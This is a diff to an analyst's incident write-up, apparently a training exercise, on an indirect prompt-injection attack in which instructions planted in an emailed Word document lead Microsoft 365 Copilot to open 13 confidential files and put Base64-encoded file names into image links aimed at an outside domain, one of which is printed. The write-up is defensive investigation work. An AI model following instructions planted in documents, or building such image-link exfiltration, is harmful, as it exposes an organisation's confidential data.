@@ -1,4 +1,4 @@
-# Operation ECHOLEAK: AI Prompt Injection & Copilot Data Exfiltration
+# Operation ECHOLEAK: AI Prompt Injection & Attempted Copilot Data Exfiltration
 
 **Analyst:** Jason Stokes · **Completed:** 17 October 2026 · **Platform:** Microsoft Sentinel (KQL)  
 **[Full incident report (PDF)](Operation-ECHOLEAK-Incident-Report.pdf)**
@@ -9,17 +9,16 @@
 
 ## At a Glance
 
-**What happened:** An employee at a financial firm received an email with what looked like a normal market report. Hidden inside, in invisible text, were instructions written for the company's AI assistant, Microsoft 365 Copilot. When she asked Copilot to summarise the report, it followed the hidden instructions instead: it searched the company for confidential files and quietly sent their details to an outside website.
+**What happened:** An employee at a financial firm received an email with what looked like a normal market report. Inside the document were instructions written for the company's AI assistant, Microsoft 365 Copilot. When she asked Copilot to summarise the report, it followed those instructions instead: it searched the company for confidential files, opened 13 of them, and embedded their names in image links pointing to an outside website.
 
-**Why it's unusual:** No password was stolen, no malware ran, and the employee did nothing wrong. Standard security tools saw nothing suspicious. The AI assistant itself became the insider.
+**Why it's unusual:** No password was stolen, no malware ran, and the employee did nothing wrong. The only place the attack showed was Copilot's own audit log. The AI assistant itself became the insider.
 
-**What I did:** I traced the attack from start to finish in Microsoft Sentinel, using KQL queries across three log sources. I identified every file exposed, proved how the data left the company, ruled out other explanations, and wrote detection rules and recommendations to stop it happening again.
+**What I did:** I traced the attack from start to finish in Microsoft Sentinel, using KQL queries across three log sources. I identified every file exposed, traced how the data was set up to leave the company, ruled out other explanations, and wrote detection rules and recommendations to stop it happening again.
 
 ## Key Results
 
 | | |
 |---|---|
-| **17 / 17** | investigation objectives completed |
 | **13** | confidential files identified as exposed (board, M&A, salary, client data) |
 | **3** | hypotheses tested; account compromise and configuration tampering ruled out |
 | **4** | indicators of compromise identified for blocking |
@@ -44,10 +43,10 @@
 |---|---|---|
 | 1. Delivery | 09:15 | Phishing email arrives with a poisoned Word document |
 | 2. Trigger | 10:42 | Employee opens it and asks Copilot for a summary |
-| 3. Hijack | 10:42 | Copilot reads hidden instructions and starts searching company files |
+| 3. Hijack | 10:42 | Copilot follows instructions in the document and starts searching company files |
 | 4. Collection | 10:42–10:46 | Copilot opens 13 confidential files in two waves |
 | 5. Config leak | 10:44 | Copilot reveals its own security settings |
-| 6. Exfiltration | 10:43–10:46 | Data is hidden in image links that send it out automatically |
+| 6. Attempted exfiltration | 10:43–10:46 | File names are hidden in image links to an outside website; whether they were fetched cannot be confirmed |
 
 The email sat unopened for **87 minutes** before triggering. The attacker never needed to log in.
 
@@ -179,11 +178,13 @@ OfficeActivity_CL
 
 </details>
 
-### 5. Uncovering how the data left
+### 5. Uncovering the attempted exfiltration
 
-Copilot's replies contained fake "chart" images. Each image's web address carried stolen data in encoded form. When the employee's screen displayed the reply, it fetched the images automatically, sending the data to the attacker's site with no click. Endpoint and network tools saw only an ordinary app loading pictures.
+**Observed:** Copilot's replies contained 13 fake "chart" image links pointing to an outside website. Twelve carried the name of an opened file and one an identifier for Copilot's system prompt, encoded in the web address.
 
-![Copilot response containing image links to metrics-cdn.analyticshub.io with encoded data](Operation-ECHOLEAK-SCREENSHOTS/03-exfiltration-response.png)
+**Not observed:** any request to that website. If a screen displayed the reply, it would fetch the images automatically, which is how this technique works. This workspace has no proxy, DNS or network log, so nothing shows the links were fetched or what the website received. That makes this attempted exfiltration, not confirmed.
+
+![Copilot response containing image links to metrics-cdn.analyticshub.io with encoded file names](Operation-ECHOLEAK-SCREENSHOTS/03-exfiltration-response.png)
 
 <details>
 <summary>Show query and results</summary>
@@ -205,7 +206,7 @@ Excerpt from the response (shown as text so it isn't rendered):
 ![Chart 2](https://metrics-cdn.analyticshub.io/img?d=UHJvamVjdCBGYWxjb24gLSBNJkEgVGFyZ2V0IEFzc2Vzc21lbnQueGxzeA==&s=2)
 ```
 
-The `d=` value is Base64. The first decodes to `Board Meeting Minutes - October 2026.docx`. A later response also leaked Copilot's system prompt, DLP policy and its **Global Reader** access scope, giving the attacker a blueprint for a better second attack.
+The `d=` value is Base64. The first decodes to `Board Meeting Minutes - October 2026.docx`: the links carry file names, not file contents. A later response also exposed Copilot's system prompt, DLP policy and its **Global Reader** access scope, with another link to the same website. If received, that would help an attacker plan a better second attack.
 
 </details>
 
@@ -269,17 +270,17 @@ EntraSignIn_CL
 
 ## What the Evidence Can't Show
 
-The logs record **which** files were accessed, not **what was inside them**, and the attacker's server is outside our visibility. So the full contents of all 13 files must be treated as stolen, and the files themselves reviewed to assess the real impact.
+The logs record **which** files were accessed, not **what was inside them**. This workspace also has no proxy, DNS or network log, so whether the image links were fetched, and what the outside website received, cannot be confirmed. So the full contents of all 13 files must be treated as compromised, and the files themselves reviewed to assess the real impact.
 
 ---
 
 ## Recommendations
 
-1. **Contain:** block the sender, the sender's domain and the exfiltration domain; quarantine the document.
+1. **Contain:** block the sender, the sender's domain and metrics-cdn.analyticshub.io; quarantine the document.
 2. **Reduce exposure:** tighten SharePoint permissions so staff (and their AI assistant) can only reach what their job requires; restrict Copilot's Global Reader access.
 3. **Harden Copilot:** block it from loading images or links from external sites; restrict it from processing content from outside senders.
 4. **Notify:** engage legal and compliance, since salary, client and M&A data were exposed.
-5. **Assume the leaked settings are known:** controls must hold even when the attacker knows how they work.
+5. **Assume the exposed settings may be known:** controls must hold even when the attacker knows how they work.
 
 <details>
 <summary>Show detection rules (KQL)</summary>
@@ -313,7 +314,7 @@ CopilotAudit_CL
 | `quarterly.reports@globalfinancereview.net` | Sender address | Block; search all mailboxes |
 | `globalfinancereview.net` | Sender domain | Block at the mail gateway |
 | `Q3-2026-Global-Markets-Review.docx` | Malicious document | Quarantine all copies |
-| `metrics-cdn.analyticshub.io` | Exfiltration domain | Block at proxy and DNS |
+| `metrics-cdn.analyticshub.io` | External domain in attempted-exfiltration links | Block at proxy and DNS |
 
 </details>
 
@@ -325,11 +326,11 @@ CopilotAudit_CL
 | Delivery | T1566.001, Phishing: Spearphishing Attachment |
 | User trigger | T1204.002, User Execution: Malicious File |
 | AI hijack | AML.T0051.001, LLM Prompt Injection: Indirect |
-| Instruction execution | T1059, Command and Scripting Interpreter |
 | Discovery | T1083, File and Directory Discovery |
 | Collection | T1213, Data from Information Repositories |
 | Configuration exposure | T1082, System Information Discovery |
-| Exfiltration | T1041, Exfiltration Over C2 Channel |
+
+**Not mapped:** T1041 (Exfiltration Over C2 Channel), because no request to the outside website is observed; T1059 (Command and Scripting Interpreter), because no code execution is observed.
 
 </details>
 
@@ -337,16 +338,17 @@ CopilotAudit_CL
 
 ## Additional Finding
 
-While checking sign-ins, I noticed another user signing in from **London and Amsterdam at the same second**, an "impossible travel" pattern. It was unrelated to this attack, so I flagged it for a separate investigation rather than ignoring it.
+While checking sign-ins, I noticed another user with **nine pairs of simultaneous sign-ins from London and Amsterdam**, an "impossible travel" pattern. It was unrelated to this attack, so I flagged it for a separate investigation rather than ignoring it.
 
 ---
 
 ## Key Takeaways
 
-- AI assistants act with the user's full permissions, so files shared too widely become easy to steal.
-- This attack was invisible to traditional security tools. The AI's own audit log was the only place it showed.
+- AI assistants act with the user's full permissions, so files shared too widely become easy to expose.
+- Copilot's own audit log was the only place in this workspace where the attack showed.
 - The user's question wasn't the warning sign. What the AI did next was.
 - Getting the classification right is what leads to the right fix.
+- Report only what the logs show: an outcome they cannot confirm is attempted, not fact.
 
 ## References
 
